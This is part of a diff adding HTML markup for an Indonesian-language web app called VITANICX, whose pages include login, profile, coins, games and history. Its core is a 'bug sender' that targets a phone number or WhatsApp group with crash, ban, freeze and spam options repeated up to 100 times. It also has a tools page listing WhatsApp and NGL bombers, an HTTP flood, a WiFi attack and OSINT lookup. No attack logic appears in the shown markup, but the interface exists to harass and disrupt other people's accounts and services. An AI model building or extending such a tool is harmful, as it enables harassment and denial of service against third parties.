+      <circle cx="45" cy="45" r="40" stroke="url(#g1)" stroke-width="1.5" stroke-dasharray="8 4"/>
+      <circle cx="45" cy="45" r="30" stroke="url(#g2)" stroke-width="1" stroke-dasharray="4 6" opacity=".6"/>
+      <defs>
+        <linearGradient id="g1" x1="0" y1="0" x2="90" y2="90" gradientUnits="userSpaceOnUse"><stop stop-color="#b347ff"/><stop offset="1" stop-color="#ff00ff"/></linearGradient>
+        <linearGradient id="g2" x1="90" y1="0" x2="0" y2="90" gradientUnits="userSpaceOnUse"><stop stop-color="#00e5ff"/><stop offset="1" stop-color="#b347ff"/></linearGradient>
+      </defs>
+    </svg>
+    <div class="ll-logo-center">
+      <svg viewBox="0 0 50 50" width="50" height="50">
+        <polygon points="25,5 45,40 5,40" fill="none" stroke="url(#gt)" stroke-width="2"/>
+        <circle cx="25" cy="27" r="8" fill="url(#gt2)"/>
+        <defs>
+          <linearGradient id="gt" x1="0" y1="0" x2="50" y2="50" gradientUnits="userSpaceOnUse"><stop stop-color="#b347ff"/><stop offset="1" stop-color="#ff00ff"/></linearGradient>
+          <radialGradient id="gt2" cx="50%" cy="50%" r="50%"><stop offset="0%" stop-color="#ffffff" stop-opacity=".9"/><stop offset="100%" stop-color="#b347ff" stop-opacity=".5"/></radialGradient>
+        </defs>
+      </svg>
+    </div>
+  </div>
+  <div class="ll-title">VITANICX</div>
+  <div class="ll-sub">CYBER SYSTEM V2.0</div>
+  <div class="ll-bar-wrap"><div class="ll-bar"></div></div>
+  <div class="ll-status" id="llStatus">INITIALIZING...</div>
+</div>
+
+<div id="toast"></div>
+<div class="overlay" id="overlay" onclick="closeSidebar()"></div>
+
+<!-- SIDEBAR -->
+<div class="sidebar" id="sidebar">
+  <div class="sidebar-head">
+    <div class="sidebar-logo">
+      <svg viewBox="0 0 40 40" width="24" height="24"><polygon points="20,3 37,34 3,34" fill="none" stroke="#fff" stroke-width="2"/><circle cx="20" cy="22" r="6" fill="#b347ff"/></svg>
+    </div>
+    <div><h2>VITANICX</h2><div style="font-family:'Share Tech Mono',monospace;font-size:.62rem;color:var(--p3);letter-spacing:2px;margin-top:2px;">CYBER SYS V2.0</div></div>
+  </div>
+  <div class="sidebar-item" onclick="window.open('https://tiktok.com/@apk_bug777','_blank');closeSidebar()"><i class="fab fa-tiktok"></i>TIKTOK</div>
+  <div class="sidebar-item" onclick="window.open('https://whatsapp.com/channel/0029VbC6gKq6WaKihBxtzx38','_blank');closeSidebar()"><i class="fab fa-whatsapp"></i>WHATSAPP CHANNEL</div>
+  
+  <div class="sidebar-item" onclick="showPage('chatPage');closeSidebar()"><i class="fas fa-user" ></i>CHAT AI</div>
+  <div class="sidebar-item" onclick="showPage('coinPage');closeSidebar()"><i class="fas fa-coins"></i>EARN COINS</div>
+  <div class="sidebar-item" onclick="openRedeemDialog();closeSidebar()"><i class="fas fa-gift"></i>REDEEM CODE</div>
+  <div class="sidebar-item" onclick="showPage('historyPage');closeSidebar()"><i class="fas fa-history"></i>RIWAYAT AKSI</div>
+  <div class="sidebar-item" onclick="showPage('gamesPage');closeSidebar()"><i class="fas fa-gamepad"></i>GAMES</div>
+  <div class="sidebar-item" onclick="showPage('rulesPage');closeSidebar()"><i class="fas fa-scroll"></i>RULES</div>
+  <div class="sidebar-item" onclick="showPage('devPage');closeSidebar()"><i class="fas fa-code"></i>DEVELOPER INFO</div>
+  <div class="sidebar-item" onclick="logout();closeSidebar()"><i class="fas fa-power-off"></i>LOG OUT</div>
+</div>
+
+<!-- ═══ AUTH PAGE ═══ -->
+<div class="page active" id="authPage">
+  <div class="auth-wrap">
+    <div class="auth-logo-wrap">
+      <div class="auth-logo-ring">
+        <svg viewBox="0 0 50 50" width="60" height="60">
+          <polygon points="25,5 45,40 5,40" fill="none" stroke="url(#ag)" stroke-width="2.5"/>
+          <circle cx="25" cy="27" r="9" fill="url(#ag2)"/>
+          <defs>
+            <linearGradient id="ag" x1="0" y1="0" x2="50" y2="50" gradientUnits="userSpaceOnUse"><stop stop-color="#ffffff"/><stop offset=".5" stop-color="#d47fff"/><stop offset="1" stop-color="#ff00ff"/></linearGradient>
+            <radialGradient id="ag2" cx="50%" cy="50%" r="50%"><stop offset="0%" stop-color="#ffffff"/><stop offset="100%" stop-color="#b347ff"/></radialGradient>
+          </defs>
+        </svg>
+      </div>
+    </div>
+    <div class="auth-logo">VITANICX</div>
+    <div class="auth-sub">CYBER SYSTEM V2.0</div>
+    <div class="auth-card">
+      <div class="auth-tabs">
+        <button class="auth-tab active" id="tabLoginBtn" onclick="switchAuth('login')">LOGIN</button>
+        <button class="auth-tab" id="tabRegBtn" onclick="switchAuth('register')">REGISTER</button>
+      </div>
+      <div id="loginForm">
+        <div class="iw"><i class="fas fa-user"></i><input type="text" id="loginUser" class="input-field" placeholder="Username"></div>
+        <div class="iw"><i class="fas fa-lock"></i><input type="password" id="loginPass" class="input-field" placeholder="Password"></div>
+        <button class="btn-primary" onclick="handleLogin()">LOGIN</button>
+      </div>
+      <div id="registerForm" style="display:none;">
+        <div class="iw"><i class="fas fa-user-plus"></i><input type="text" id="regUser" class="input-field" placeholder="Username"></div>
+        <div class="iw"><i class="fas fa-lock"></i><input type="password" id="regPass" class="input-field" placeholder="Password"></div>
+        <div class="iw"><i class="fas fa-lock"></i><input type="password" id="regConfirm" class="input-field" placeholder="Konfirmasi Password"></div>
+        <div class="iw"><i class="fas fa-calendar"></i><input type="date" id="regExpiry" class="input-field" style="padding-left:44px;" value="2026-12-31"></div>
+        <button class="btn-primary" onclick="handleRegister()">⚡ BUAT AKUN</button>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ═══ HOME PAGE ═══ -->
+<div class="page" id="homePage">
+  <div class="header">
+    <div class="menu-icon" onclick="toggleSidebar()"><span></span><span></span><span></span></div>
+    <div class="header-title">VITANICX</div>
+    <div class="header-icons">
+      <div class="icon-btn" onclick="showPage('bugPage')"><i class="fas fa-bug"></i></div>
+      <div class="icon-btn" onclick="showPage('profilePage')"><i class="fas fa-id-card"></i></div>
+    </div>
+  </div>
+  <div class="coin-bar"><i class="fas fa-coins"></i> <span id="homeCoin">0</span> COINS &nbsp;•&nbsp; <span style="color:var(--cyan);font-size:.72rem;cursor:pointer;" onclick="openRedeemDialog()"> REDEEM</span></div>
+  <div class="main-content">
+    <div class="welcome-banner">
+      <div class="welcome-text">SELAMAT DATANG</div>
+      <div class="welcome-name" id="homeProfileName">USER</div>
+      <div style="margin-top:6px;" class="badge" id="homeBadge">⚡ MEMBER</div>
+    </div>
+    <div class="glow-card">
+      <div class="sect"><i class="fas fa-microchip"></i> DEVICE FINGERPRINT</div>
+      <div class="device-card" style="margin-bottom:0;border:none;padding:0;background:transparent;">
+        <div class="d-row"><span class="d-label">IP PUBLIC</span><span class="d-val" id="d_ip">Loading...</span></div>
+        <div class="d-row"><span class="d-label">BROWSER</span><span class="d-val" id="d_browser">-</span></div>
+        <div class="d-row"><span class="d-label">OS</span><span class="d-val" id="d_os">-</span></div>
+        <div class="d-row"><span class="d-label">RAM</span><span class="d-val" id="d_ram">-</span></div>
+        <div class="d-row"><span class="d-label">CPU CORES</span><span class="d-val" id="d_cpu">-</span></div>
+        <div class="d-row"><span class="d-label">BATTERY</span><span class="d-val" id="d_bat">-</span></div>
+        <div class="d-row"><span class="d-label">CONNECTION</span><span class="d-val" id="d_net">-</span></div>
+        <div class="d-row"><span class="d-label">SCREEN</span><span class="d-val" id="d_screen">-</span></div>
+        <div class="d-row"><span class="d-label">TIMEZONE</span><span class="d-val" id="d_tz">-</span></div>
+      </div>
+    </div>
+    <div class="stat-row">
+      <div><i class="fas fa-hourglass-half"></i><span id="expiryDisplay">-</span></div>
+      <div><i class="fas fa-circle" style="color:var(--green);font-size:.5rem;"></i>Online: 1.3k</div>
+    </div>
+    <div class="sect"><i class="fas fa-rocket"></i> QUICK ACCESS</div>
+    <button class="btn-large btn-neon" onclick="showPage('bugPage')"><i class="fas fa-bug"></i>VITANICX BUG v1<span class="cost-badge">10</span></button>
+    <button class="btn-large btn-cyan" onclick="showPage('toolsPage')"><i class="fas fa-toolbox"></i>TOOLS CENTER</button>
+    <button class="btn-large" onclick="showPage('gamesPage')"><i class="fas fa-gamepad"></i>GAMES CENTER</button>
+    <button class="btn-large btn-gold" onclick="showPage('coinPage')"><i class="fas fa-coins"></i>EARN COINS (+5 per quiz)</button>
+    <button class="btn-large" onclick="openRedeemDialog()"><i class="fas fa-gift"></i>REDEEM CODE</button>
+    <button class="btn-large" onclick="showPage('historyPage')"><i class="fas fa-history"></i>RIWAYAT AKSI</button>
+  </div>
+  <div class="bottom-nav">
+    <div class="nav-item active" onclick="showPage('homePage')"><i class="fas fa-home"></i><span>HOME</span></div>
+    <div class="nav-item" onclick="showPage('bugPage')"><i class="fas fa-bug"></i><span>BUG</span></div>
+    <div class="nav-item" onclick="showPage('toolsPage')"><i class="fas fa-toolbox"></i><span>TOOLS</span></div>
+    <div class="nav-item" onclick="showPage('gamesPage')"><i class="fas fa-gamepad"></i><span>GAMES</span></div>
+    <div class="nav-item" onclick="showPage('profilePage')"><i class="fas fa-user"></i><span>PROFIL</span></div>
+  </div>
+  <div class="coins-float" onclick="showPage('coinPage')"><i class="fas fa-coins"></i><span id="homeNavCoin">0</span></div>
+</div>
+
+<!-- ═══ BUG PAGE ═══ -->
+<div class="page" id="bugPage">
+  <div class="header">
+    <div class="menu-icon" onclick="toggleSidebar()"><span></span><span></span><span></span></div>
+    <div class="header-title">BUG SENDER v1</div>
+    <div class="header-icons">
+      <div class="icon-btn" onclick="showPage('homePage')"><i class="fas fa-home"></i></div>
+      <div class="icon-btn" onclick="showPage('profilePage')"><i class="fas fa-id-card"></i></div>
+    </div>
+  </div>
+  <div class="coin-bar"><i class="fas fa-coins"></i><span id="bugCoin">0</span> COINS &nbsp;|&nbsp; <span style="color:var(--gold);">Biaya: 10 COIN</span></div>
+  <div class="main-content">
+    <div class="profile-card" onclick="showPage('profilePage')" style="cursor:pointer;">
+      <div class="avatar-wrap"><div class="avatar-lg" id="bugAvatar"></div></div>
+      <div><div id="bugProfileName" style="font-family:'Orbitron',monospace;font-size:.9rem;letter-spacing:2px;color:var(--w);">USER</div><div class="badge" id="bugBadge">⚡ MEMBER</div></div>
+    </div>
+    <div class="mode-tabs">
+      <div class="mode-btn active" id="modeNumBtn" onclick="selectBugMode('number')"><i class="fas fa-phone"></i>BUG NOMOR</div>
+      <div class="mode-btn" id="modeGrpBtn" onclick="selectBugMode('group')"><i class="fas fa-users"></i>BUG GROUP</div>
+    </div>
+    <div class="target-group active" id="tgNum"><div class="iw"><i class="fas fa-phone"></i><input type="text" id="numTarget" class="input-field" placeholder="+628xxxxxxxxxx"></div></div>
+    <div class="target-group" id="tgGrp"><div class="iw"><i class="fas fa-link"></i><input type="text" id="grpTarget" class="input-field" placeholder="https://chat.whatsapp.com/..."></div></div>
+    <select id="bugSelect" class="input-field">
+      <option value="">— PILIH JENIS BUG —</option>
+      <optgroup label="💥 CRASH"><option value="crash_wa">💥 CRASH WHATSAPP</option><option value="crash_hard">💥 CRASH HARD</option><option value="crash_loop">💥 CRASH LOOP</option></optgroup>
+      <optgroup label="🔴 BANNED"><option value="ban_perm">🔴 BAN PERMANEN</option><option value="ban_temp">🟡 BAN SEMENTARA</option><option value="ban_nomor">🔴 BAN NOMOR</option><option value="ban_group">🔴 BAN GROUP</option></optgroup>
+      <optgroup label="🐛 BUG LAIN"><option value="delay">⏳ DELAY X INVIS</option><option value="forclose">🔥 FORCLOSE</option><option value="forclose_grp">🔥 FORCLOSE GROUP</option><option value="kilchars">☠️ KILCHARS (GRUP)</option><option value="spam_notif">🔔 SPAM NOTIF</option><option value="blank_msg">⬛ BLANK MESSAGE</option><option value="emoji_bomb">💣 EMOJI BOMB</option><option value="freeze">🧊 FREEZE WA</option></optgroup>
+    </select>
+    <select id="bugRepeat" class="input-field">
+      <option value="1">🔁 Kirim 1x</option><option value="5">🔁 Kirim 5x</option><option value="10">🔁 Kirim 10x</option><option value="50">🔁 Kirim 50x</option><option value="100">🔁 Kirim 100x</option>
+    </select>
+    <div class="prog-wrap"><div class="prog-fill" id="bugProg" style="width:0%"></div></div>
+    <button class="btn-large btn-neon" onclick="sendBugAttack()"><i class="fas fa-paper-plane"></i>KIRIM BUG<span class="cost-badge">10</span></button>
+    <button class="btn-large" onclick="showPage('historyPage')"><i class="fas fa-history"></i>LIHAT RIWAYAT</button>
+  </div>
+  <div class="bottom-nav">
+    <div class="nav-item" onclick="showPage('homePage')"><i class="fas fa-home"></i><span>HOME</span></div>
+    <div class="nav-item active"><i class="fas fa-bug"></i><span>BUG</span></div>
+    <div class="nav-item" onclick="showPage('toolsPage')"><i class="fas fa-toolbox"></i><span>TOOLS</span></div>
+    <div class="nav-item" onclick="showPage('gamesPage')"><i class="fas fa-gamepad"></i><span>GAMES</span></div>
+    <div class="nav-item" onclick="showPage('profilePage')"><i class="fas fa-user"></i><span>PROFIL</span></div>
+  </div>
+  <div class="coins-float" onclick="showPage('coinPage')"><i class="fas fa-coins"></i><span id="bugNavCoin">0</span></div>
+</div>
+
+<!-- ═══ TOOLS PAGE ═══ -->
+<div class="page" id="toolsPage">
+  <div class="header">
+    <div class="menu-icon" onclick="toggleSidebar()"><span></span><span></span><span></span></div>
+    <div class="header-title">TOOLS CENTER</div>
+    <div class="header-icons">
+      <div class="icon-btn" onclick="showPage('homePage')"><i class="fas fa-home"></i></div>
+      <div class="icon-btn" onclick="showPage('profilePage')"><i class="fas fa-id-card"></i></div>
+    </div>
+  </div>
+  <div class="coin-bar"><i class="fas fa-coins"></i><span id="toolsCoin">0</span> COINS &nbsp;|&nbsp; <span style="color:#ff8800;font-size:.72rem;">25 coins buka tool terkunci</span></div>
+  <div class="main-content">
+    <div class="sect"><i class="fas fa-toolbox"></i> TOOLS DASHBOARD</div>
+    <div class="tools-grid">
+      <div class="tool-card" onclick="openToolIP()"><i class="fas fa-map-marker-alt" style="color:var(--cyan);"></i>IP TRACKER<span class="cost-badge">10</span></div>
+      <div class="tool-card" onclick="openTelegramTool()"><i class="fab fa-telegram" style="color:#29b6f6;"></i>TELEGRAM SEND<span class="cost-badge">10</span></div>
+      <div class="tool-card" onclick="openToolNGL()"><i class="fas fa-envelope-open-text"></i>NGL BOMBER<span class="cost-badge">10</span></div>
+      <div class="tool-card" onclick="openToolWABomb()"><i class="fab fa-whatsapp" style="color:#25d366;"></i>WA BOMBER<span class="cost-badge">10</span></div>
+      <div class="tool-card locked" id="toolDDoS" onclick="checkUnlockTool('toolDDoS','ddos',openDDoSTool)"><i class="fas fa-bolt" style="color:#ff4466;"></i>HTTP FLOOD<span class="locked-badge" id="badgeDDoS">25</span></div>
+      <div class="tool-card locked" id="toolNet" onclick="checkUnlockTool('toolNet','network',openNetScanner)"><i class="fas fa-wifi"></i>NET SCANNER<span class="locked-badge" id="badgeNet">25</span></div>
+      <div class="tool-card locked" id="toolOSINT" onclick="checkUnlockTool('toolOSINT','osint',openOSINT)"><i class="fas fa-eye"></i>OSINT LOOKUP<span class="locked-badge" id="badgeOSINT">25</span></div>
+      <div class="tool-card locked" id="toolWifi" onclick="checkUnlockTool('toolWifi','wifi',openWifiAttack)"><i class="fas fa-broadcast-tower" style="color:var(--gold);"></i>WIFI ATTACK<span class="locked-badge" id="badgeWifi">25</span></div>
+    </div>
+    <div style="margin-top:14px;">
+      <div class="sect"><i class="fas fa-robot"></i> AI ASSISTANT</div>
+      <div class="tool-card" onclick="showPage('chatPage')" style="flex-direction:row;justify-content:flex-start;gap:14px;padding:16px;width:100%;border-color:var(--p3);background:linear-gradient(135deg,rgba(80,0,160,.2),rgba(20,0,60,.8));">
+        <i class="fas fa-user";font-size:1.6rem;flex-shrink:0;"></i>
+        <div style="text-align:left;">
+          <div style="color:var(--w);font-size:.78rem;letter-spacing:1px;">CHAT AI — VITA</div>
+          <div style="color:var(--t2);font-size:.65rem;font-family:'Share Tech Mono',monospace;margin-top:3px;">AI • Powered by Celow</div>
+        </div>
+        <span style="margin-left:auto;font-size:.65rem;background:linear-gradient(135deg,rgba(255,105,180,.2),rgba(80,0,160,.3));border:1px solid #ff69b4;border-radius:8px;padding:2px 8px;color:#ff69b4;">FREE</span>
+      </div>
+    </div>
+  </div>
+  <div class="bottom-nav">
+    <div class="nav-item" onclick="showPage('homePage')"><i class="fas fa-home"></i><span>HOME</span></div>
+    <div class="nav-item" onclick="showPage('bugPage')"><i class="fas fa-bug"></i><span>BUG</span></div>
+    <div class="nav-item active"><i class="fas fa-toolbox"></i><span>TOOLS</span></div>
+    <div class="nav-item" onclick="showPage('gamesPage')"><i class="fas fa-gamepad"></i><span>GAMES</span></div>
+    <div class="nav-item" onclick="showPage('profilePage')"><i class="fas fa-user"></i><span>PROFIL</span></div>
+  </div>
+  <div class="coins-float" onclick="showPage('coinPage')"><i class="fas fa-coins"></i><span id="toolsNavCoin">0</span></div>
+</div>
+
+<!-- ═══ PROFILE PAGE ═══ -->
+<div class="page" id="profilePage">
+  <div class="header">
+    <div class="menu-icon" onclick="toggleSidebar()"><span></span><span></span><span></span></div>
+    <div class="header-title">PROFIL</div>
+    <div class="header-icons">
+      <div class="icon-btn" onclick="showPage('homePage')"><i class="fas fa-home"></i></div>
+      <div class="icon-btn" onclick="showPage('bugPage')"><i class="fas fa-bug"></i></div>
+    </div>
+  </div>
+  <div class="coin-bar"><i class="fas fa-coins"></i><span id="profCoin">0</span> COINS</div>
+  <div class="main-content">
+    <div style="display:flex;flex-direction:column;align-items:center;margin-bottom:20px;">
+      <div style="position:relative;margin-bottom:14px;">
+        <div class="avatar-lg" id="profAvatarBig" style="width:88px;height:88px;font-size:3rem;" onclick="openAvatarPicker()"></div>
+        <div class="avatar-edit" onclick="openAvatarPicker()"><i class="fas fa-camera"></i></div>
+      </div>
+      <div id="profileUsername" style="font-family:'Orbitron',monospace;font-size:1.1rem;letter-spacing:3px;background:linear-gradient(90deg,var(--w),var(--p3));-webkit-background-clip:text;-webkit-text-fill-color:transparent;background-clip:text;"></div>
+      <div class="badge" id="profBadge" style="margin-top:6px;">⚡ MEMBER</div>
+    </div>
+    <div class="sect"><i class="fas fa-id-badge"></i> AKUN INFO</div>
+    <div style="display:flex;flex-direction:column;gap:9px;margin-bottom:16px;">
+      <div class="pass-reveal"><span class="label"><i class="fas fa-user" style="color:var(--p3);margin-right:6px;"></i>Username</span><span class="val" id="profUname">-</span></div>
+      <div class="pass-reveal"><span class="label"><i class="fas fa-lock" style="color:var(--p3);margin-right:6px;"></i>Password</span><span class="val" id="profPassMasked">-</span><span class="toggle" onclick="togglePassReveal()"><i class="fas fa-eye" id="eyeIcon"></i></span></div>
+    </div>
+    <div class="stat-row">
+      <div><i class="fas fa-calendar-alt"></i>Exp: <span id="profileExp">-</span></div>
+      <div><i class="fas fa-key"></i>Role: <span id="profRole">MEMBER</span></div>
+    </div>
+    <div class="stat-row">
+      <div><i class="fas fa-coins" style="color:var(--gold);"></i><span id="profCoinStat">0</span> Coins</div>
+      <div><i class="fas fa-circle" style="color:var(--green);font-size:.5rem;"></i>Online: 1.3k</div>
+    </div>
+    <button class="btn-large" onclick="togglePasswordPanel()"><i class="fas fa-sync-alt"></i>GANTI PASSWORD</button>
+    <div id="passwordPanel" style="display:none;margin-bottom:14px;">
+      <input type="password" id="oldPass" class="input-field" placeholder="Password Lama" style="padding-left:16px;">
+      <input type="password" id="newPass1" class="input-field" placeholder="Password Baru" style="padding-left:16px;">
+      <input type="password" id="newPass2" class="input-field" placeholder="Konfirmasi Baru" style="padding-left:16px;">
+      <button class="btn-primary" onclick="changePassword()">SIMPAN</button>
+    </div>
+    <button class="btn-large btn-gold" onclick="openRedeemDialog()"><i class="fas fa-gift"></i>REDEEM CODE</button>
+    <button class="btn-large btn-red" onclick="logout()"><i class="fas fa-power-off"></i>LOGOUT</button>
+  </div>
+  <div class="bottom-nav">
+    <div class="nav-item" onclick="showPage('homePage')"><i class="fas fa-home"></i><span>HOME</span></div>
+    <div class="nav-item" onclick="showPage('bugPage')"><i class="fas fa-bug"></i><span>BUG</span></div>
+    <div class="nav-item" onclick="showPage('toolsPage')"><i class="fas fa-toolbox"></i><span>TOOLS</span></div>
+    <div class="nav-item" onclick="showPage('gamesPage')"><i class="fas fa-gamepad"></i><span>GAMES</span></div>
+    <div class="nav-item active"><i class="fas fa-user"></i><span>PROFIL</span></div>
+  </div>
+  <div class="coins-float" onclick="showPage('coinPage')"><i class="fas fa-coins"></i><span id="profNavCoin">0</span></div>
+</div>
+
+<!-- ═══ COIN PAGE ═══ -->
+<div class="page" id="coinPage">
+  <div class="header">
+    <div class="menu-icon" onclick="toggleSidebar()"><span></span><span></span><span></span></div>
+    <div class="header-title">EARN COINS</div>
+    <div class="header-icons"><div class="icon-btn" onclick="showPage('homePage')"><i class="fas fa-home"></i></div></div>
+  </div>
+  <div class="coin-bar"><i class="fas fa-coins"></i><span id="coinPageDisp">0</span> COINS</div>
+  <div class="main-content">
+    <div class="sect"><i class="fas fa-brain"></i> KUIS BERHADIAH (+5 COIN)</div>
+    <div class="quiz-box" id="quizBox">
+      <div class="quiz-q" id="quizQ">Memuat soal...</div>
+      <div class="prog-wrap"><div class="prog-fill" id="quizProgFill" style="width:0%"></div></div>
+      <div class="quiz-opts" id="quizOpts"></div>
+      <div id="quizResult" style="margin-top:10px;font-family:'Share Tech Mono',monospace;font-size:.82rem;min-height:20px;"></div>
+    </div>
+    <div style="margin-top:12px;text-align:center;color:var(--t2);font-size:.75rem;font-family:'Share Tech Mono',monospace;padding:10px;background:rgba(10,0,28,.6);border-radius:12px;border:1px solid rgba(102,0,204,.2);">Benar +5 coin &nbsp;|&nbsp; Bug/Tools -10 coin &nbsp;|&nbsp; Unlock tool -25 coin</div>
+    <div style="margin-top:14px;">
+      <div class="sect"><i class="fas fa-gift"></i> REDEEM CODE</div>
+      <button class="btn-large btn-gold" onclick="openRedeemDialog()"><i class="fas fa-gift"></i>MASUKKAN KODE REDEEM</button>
+    </div>
+    <div style="margin-top:14px;">
+      <div class="sect"><i class="fas fa-gamepad"></i> EARN DARI GAMES</div>
+      <button class="btn-large" onclick="showPage('gamesPage')"><i class="fas fa-gamepad"></i>MAIN GAMES (+3 COIN PER MENANG)</button>
+    </div>
+  </div>
+  <div class="bottom-nav">
+    <div class="nav-item" onclick="showPage('homePage')"><i class="fas fa-home"></i><span>HOME</span></div>
+    <div class="nav-item" onclick="showPage('bugPage')"><i class="fas fa-bug"></i><span>BUG</span></div>
+    <div class="nav-item" onclick="showPage('toolsPage')"><i class="fas fa-toolbox"></i><span>TOOLS</span></div>
+    <div class="nav-item" onclick="showPage('gamesPage')"><i class="fas fa-gamepad"></i><span>GAMES</span></div>
+    <div class="nav-item" onclick="showPage('profilePage')"><i class="fas fa-user"></i><span>PROFIL</span></div>
+  </div>
+</div>
+
+<!-- ═══ HISTORY PAGE ═══ -->
+<div class="page" id="historyPage">
+  <div class="header">
+    <div class="menu-icon" onclick="toggleSidebar()"><span></span><span></span><span></span></div>
+    <div class="header-title">RIWAYAT AKSI</div>
+    <div class="header-icons"><div class="icon-btn" onclick="showPage('homePage')"><i class="fas fa-home"></i></div></div>
+  </div>
+  <div class="main-content" style="padding-top:16px;">
+    <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:10px;">
+      <div class="sect" style="margin-bottom:0;border:none;flex:1;"><i class="fas fa-history"></i> LOG AKTIVITAS</div>
+      <button onclick="clearHistory()" style="background:rgba(40,0,0,.8);border:1px solid #ff4466;border-radius:12px;padding:7px 14px;font-family:'Orbitron',monospace;font-size:.65rem;color:#ff4466;cursor:pointer;letter-spacing:1px;"><i class="fas fa-trash"></i> HAPUS</button>
+    </div>
+    <div id="historyList"><div style="text-align:center;color:var(--t2);padding:40px;font-family:'Share Tech Mono',monospace;font-size:.82rem;opacity:.6;">Belum ada riwayat aktivitas.</div></div>
+  </div>
+  <div class="bottom-nav">
+    <div class="nav-item" onclick="showPage('homePage')"><i class="fas fa-home"></i><span>HOME</span></div>
+    <div class="nav-item" onclick="showPage('bugPage')"><i class="fas fa-bug"></i><span>BUG</span></div>
+    <div class="nav-item" onclick="showPage('toolsPage')"><i class="fas fa-toolbox"></i><span>TOOLS</span></div>
+    <div class="nav-item" onclick="showPage('gamesPage')"><i class="fas fa-gamepad"></i><span>GAMES</span></div>
+    <div class="nav-item" onclick="showPage('profilePage')"><i class="fas fa-user"></i><span>PROFIL</span></div>
+  </div>
+</div>
+
+<!-- ═══ GAMES PAGE ═══ -->
+<div class="page" id="gamesPage">
+  <div class="header">
+    <div class="menu-icon" onclick="toggleSidebar()"><span></span><span></span><span></span></div>
+    <div class="header-title">GAMES CENTER</div>
+    <div class="header-icons"><div class="icon-btn" onclick="showPage('homePage')"><i class="fas fa-home"></i></div></div>
+  </div>
+  <div class="coin-bar"><i class="fas fa-coins"></i><span id="gamesCoin">0</span> COINS &nbsp;|&nbsp; <span style="color:var(--green);font-size:.72rem;">Menang +3 Coin!</span></div>
+  <div class="main-content">
+    <div class="sect"><i class="fas fa-gamepad"></i> PILIH GAME</div>
+    <div class="games-grid">
+      <div class="game-card" onclick="openGame('snake')"><i class="fas fa-snake"></i>SNAKE<span class="reward-badge">+3 Coin</span></div>
+      <div class="game-card" onclick="openGame('memory')"><i class="fas fa-brain"></i>MEMORY<span class="reward-badge">+3 Coin</span></div>
+      <div class="game-card" onclick="openGame('flappy')"><i class="fas fa-dove"></i>FLAPPY BUG<span class="reward-badge">+3 Coin</span></div>
+      <div class="game-card" onclick="openGame('tictactoe')"><i class="fas fa-th"></i>TIC TAC TOE<span class="reward-badge">+3 Coin</span></div>
+    </div>
+    <div style="margin-top:12px;background:rgba(10,0,28,.6);border:1px solid rgba(102,0,204,.2);border-radius:14px;padding:12px;font-family:'Share Tech Mono',monospace;font-size:.75rem;color:var(--t2);text-align:center;">
+      🎮 Setiap kemenangan = +3 Coin &nbsp;|&nbsp; Highscore disimpan otomatis
+    </div>
+  </div>
+  <div class="bottom-nav">
+    <div class="nav-item" onclick="showPage('homePage')"><i class="fas fa-home"></i><span>HOME</span></div>
+    <div class="nav-item" onclick="showPage('bugPage')"><i class="fas fa-bug"></i><span>BUG</span></div>
+    <div class="nav-item" onclick="showPage('toolsPage')"><i class="fas fa-toolbox"></i><span>TOOLS</span></div>
+    <div class="nav-item active"><i class="fas fa-gamepad"></i><span>GAMES</span></div>
+    <div class="nav-item" onclick="showPage('profilePage')"><i class="fas fa-user"></i><span>PROFIL</span></div>
+  </div>
+  <div class="coins-float" onclick="showPage('coinPage')"><i class="fas fa-coins"></i><span id="gamesNavCoin">0</span></div>
+</div>
+
+<!-- ═══════════ DIALOGS ═══════════ -->
+
+<!-- Generic -->
+<div class="dialog-overlay" id="dialog">
+  <div class="dialog-box">
+    <i id="dialogIcon" class="fas fa-check-circle" style="color:var(--green);"></i>
+    <h3 id="dialogMsg">-</h3>
+    <div class="prog-wrap"><div class="prog-fill" id="dialogProg" style="width:0%"></div></div>
+    <button class="dialog-close" onclick="document.getElementById('dialog').classList.remove('active')">OK</button>
+  </div>
+</div>
+
+<!-- Attack Result -->
+<div class="dialog-overlay" id="attackDlg">
+  <div class="dialog-box">
+    <i id="atkIcon" class="fas fa-bolt" style="color:var(--p3);"></i>
+    <h3 id="atkTitle">MEMPROSES...</h3>
+    <div class="prog-wrap"><div class="prog-fill" id="atkProg" style="width:0%"></div></div>
+    <div id="atkBody" style="margin:12px 0;font-size:.8rem;line-height:2;color:var(--t2);font-family:'Share Tech Mono',monospace;text-align:left;"></div>
+    <button class="btn-primary" onclick="document.getElementById('attackDlg').classList.remove('active')">OK</button>
+  </div>
+</div>
+
+<!-- IP Tracker -->
+<div class="dialog-overlay" id="ipDlg">
+  <div class="dialog-box" style="max-width:440px;">
+    <i class="fas fa-map-marker-alt" style="color:var(--cyan);"></i>
+    <h3>IP / WEBSITE TRACKER</h3>
+    <div class="iw" style="margin:14px 0;"><i class="fas fa-globe"></i><input type="text" id="ipTarget" class="input-field" placeholder="IP atau Domain (8.8.8.8)"></div>
+    <button class="btn-primary" onclick="doIPTrack()">TRACK &nbsp;<span class="cost-badge">10</span></button>
+    <div id="ipResult"></div>
+    <button class="dialog-close" onclick="document.getElementById('ipDlg').classList.remove('active')">TUTUP</button>
+  </div>
+</div>
+
+<!-- Telegram -->
+<div class="dialog-overlay" id="tgDlg">
+  <div class="dialog-box" style="max-width:440px;">
+    <i class="fab fa-telegram" style="color:#29b6f6;"></i>
+    <h3>TELEGRAM AUTO SEND</h3>
+    <div class="iw" style="margin:12px 0 0;"><i class="fas fa-at"></i><input type="text" id="tgTarget" class="input-field" placeholder="@username / ChatID"></div>
+    <div class="iw"><i class="fas fa-key"></i><input type="text" id="tgToken" class="input-field" placeholder="Bot Token (123456:ABC...)"></div>
+    <textarea id="tgMsg" class="input-field" rows="3" placeholder="Pesan..."></textarea>
+    <div class="settings-panel">
+      <label><i class="fas fa-redo"></i> JUMLAH KIRIM</label>
+      <select id="tgRepeat" class="input-field" style="margin-bottom:0;"><option value="1">1x</option><option value="5">5x</option><option value="10">10x</option><option value="25">25x</option><option value="50">50x</option></select>
+      <label><i class="fas fa-clock"></i> JEDA ANTAR PESAN</label>
+      <select id="tgDelay" class="input-field" style="margin-bottom:0;"><option value="300">Cepat 300ms</option><option value="700">Normal 700ms</option><option value="1500">Lambat 1.5s</option><option value="3000">Sangat Lambat 3s</option></select>
+    </div>
+    <div class="prog-wrap"><div class="prog-fill" id="tgProg" style="width:0%"></div></div>
+    <button class="btn-primary" onclick="doTelegramSend()">SEND &nbsp;<span class="cost-badge">10</span></button>
+    <div id="tgResult" style="margin-top:10px;"></div>
